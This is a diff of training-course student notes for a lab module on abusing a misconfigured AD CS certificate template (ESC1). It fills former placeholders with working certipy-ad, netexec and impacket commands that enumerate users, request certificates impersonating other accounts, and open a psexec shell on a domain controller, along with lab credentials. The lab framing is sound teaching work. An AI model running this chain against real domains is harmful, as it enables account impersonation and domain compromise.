@@ -2,14 +2,19 @@
 id: M10-STUDENT
 title: M10 Student Notes
 type: student-notes
-status: in-review
-version: "0.9.0"
+status: validated
+version: "1.0.0"
 owner: TCOD
 audience: [cadre, student]
 export: include
-last_reviewed: 2026-08-07
+last_reviewed: 2026-09-22
 tags: [student-notes, active-directory, ad-cs, esc1, certificates, patch-state]
 module: M10
+reviewers:
+  - technical-reviewer
+  - instructional-reviewer
+approved_by: TCOD
+release_date: 2026-09-22
 ---
 
 # M10 Student Notes
@@ -177,9 +182,9 @@ For M10, the AD CS lab state is already present in LAB-03. The template and supp
 The M10 setup includes:
 
 ```text
-CODEC-M10-Cert-Enrollers
+CODEC-M10-Cert-Users
 m10.certuser
-CODEC-M10-UserAuth
+CODEC-M10
 ```
 
 The naming is intentionally different from the rest of the LAB-03 scenario naming style. These are course-control objects, not normal scenario users or business identities.
@@ -290,12 +295,12 @@ Students must not continue into additional enumeration, workstation exploration,
 > [!important]
 > The goal is to prove the trust failure once, explain the impact, collect evidence, and stop.
 
-## Student Workflow Placeholders
+## Student Workflow
 
 ### 1. Confirm requester context
 
-```text
-<PLACEHOLDER - CONFIRM M10 CERT REQUESTER CONTEXT>
+```bash
+nxc smb 10.10.10.10 -d lospollos.local -u m10.certuser -p 'P@ssw0rd123!'
 ```
 
 Expected interpretation:
@@ -324,13 +329,33 @@ This distinction is central to the module.
 
 ### 2. Review the template
 
-```text
-<PLACEHOLDER - ENUMERATE OR DISPLAY CODEC-M10-USERAUTH TEMPLATE>
+Find vulnerable template:
+```bash
+certipy-ad find \
+  -u 'm10.certuser@lospollos.local' \
+  -p 'P@ssw0rd123!' \
+  -dc-ip 10.10.10.10 \
+  -target lospollos.local \
+  -ns 10.10.10.10 \
+  -vulnerable
+```
+
+In case of resolution error:
+```bash
+sudo bash -c 'cat > /etc/resolv.conf <<EOF
+nameserver 10.10.10.10
+search lospollos.local
+EOF'
+```
+
+Display the template:
+```bash
+cat 20260922063713_Certipy.txt
 ```
 
 Identify:
 
-- the template name is `CODEC-M10-UserAuth`;
+- the template name is `CODEC-M10`;
 - the template is authentication-capable;
 - the requester can supply identity information in the request;
 - enrollment is available to the controlled M10 group;
@@ -347,8 +372,50 @@ The certificate template allows a controlled low-privileged requester to obtain 
 
 ### 3. Request certificate for approved identity
 
+Find Domain SID
+
+```bash
+nxc ldap 10.10.10.10 -d lospollos.local -u w.white -p "Password1" --get-sid
+```
+
+Find RID (relative identifier) for our target:
+```bash
+impacket-samrdump lospollos.local/m10.certuser:'P@ssw0rd123!'@10.10.10.10
+```
+
+Example RIDs
 ```text
-<PLACEHOLDER - REQUEST CERTIFICATE FOR APPROVED IDENTITY>
+Found user: Administrator, uid = 500
+Found user: Guest, uid = 501
+Found user: krbtgt, uid = 502
+Found user: g.fring, uid = 1103
+Found user: superlab_svc, uid = 1104
+Found user: w.white, uid = 1105
+Found user: j.pinkman, uid = 1106
+Found user: svc_printer, uid = 1109
+Found user: ehrmantraut, uid = 1113
+Found user: super.admin, uid = 1114
+Found user: m10.certuser, uid = 1116
+```
+
+Construct final target SID:
+```
+DOMAIN SID + RID
+```
+
+Request Certificate (ESC1 + SID)
+```bash
+certipy-ad req \
+  -u 'm10.certuser@lospollos.local' \
+  -p 'P@ssw0rd123!' \
+  -dc-ip 10.10.10.10 \
+  -dc-host HERMANOS-DC.lospollos.local \
+  -target HERMANOS-DC.lospollos.local \
+  -ca 'lospollos-HERMANOS-DC-CA' \
+  -template 'CODEC-M10' \
+  -upn 'g.fring@lospollos.local' \
+  -sid 'S-1-5-21-2146669661-3929778639-2536249391-1103' \
+  -debug
 ```
 
 Approved primary identity:
@@ -373,8 +440,18 @@ The requester did not obtain `g.fring`'s password. The requester did not crack `
 
 ### 4. Use certificate-based authentication
 
-```text
-<PLACEHOLDER - AUTHENTICATE USING ISSUED CERTIFICATE MATERIAL>
+Authenticate using certificate:
+```bash
+certipy-ad auth -pfx g.fring.pfx -dc-ip 10.10.10.10 
+```
+
+Netexec with pfx:
+```bash
+nxc smb 10.10.10.10 \
+  -d lospollos.local \
+  -u g.fring \
+  --pfx-cert g.fring.pfx \
+  --kdcHost 10.10.10.10
 ```
 
 Expected interpretation:
@@ -393,8 +470,10 @@ g.fring
 
 ### 5. Perform one approved validation action
 
-```text
-<PLACEHOLDER - APPROVED G.FRING VALIDATION ACTION>
+Use TGT:
+```bash
+export KRB5CCNAME=g.fring.ccache
+impacket-psexec -k -no-pass -dc-ip 10.10.10.10 hermanos-dc.lospollos.local
 ```
 
 The validation action should prove identity impact without expanding the exercise.
@@ -421,8 +500,18 @@ m10.certuser was able to obtain authentication material for g.fring through a mi
 
 ### Optional instructor comparison: `j.pinkman`
 
-```text
-<PLACEHOLDER - OPTIONAL J.PINKMAN COMPARISON DEMONSTRATION>
+```bash
+certipy-ad req \
+  -u 'm10.certuser@lospollos.local' \
+  -p 'P@ssw0rd123!' \
+  -dc-ip 10.10.10.10 \
+  -dc-host HERMANOS-DC.lospollos.local \
+  -target HERMANOS-DC.lospollos.local \
+  -ca 'lospollos-HERMANOS-DC-CA' \
+  -template 'CODEC-M10' \
+  -upn 'j.pinkman@lospollos.local' \
+  -sid 'S-1-5-21-2146669661-3929778639-2536249391-1106' \
+  -debug
 ```
 
 This comparison is optional and instructor-directed. Its purpose is to show that the issue is not limited to `g.fring`.
@@ -765,10 +854,6 @@ No local privilege-escalation testing.
 This section is optional enrichment, not a required defender-course deliverable.
 
 If assigned, choose one or two cases from the briefing table and complete a short triage card for each one.
-
-```text
-<PLACEHOLDER - M10 PATCH-STATE TRIAGE CARD>
-```
 
 Each card should answer:
 
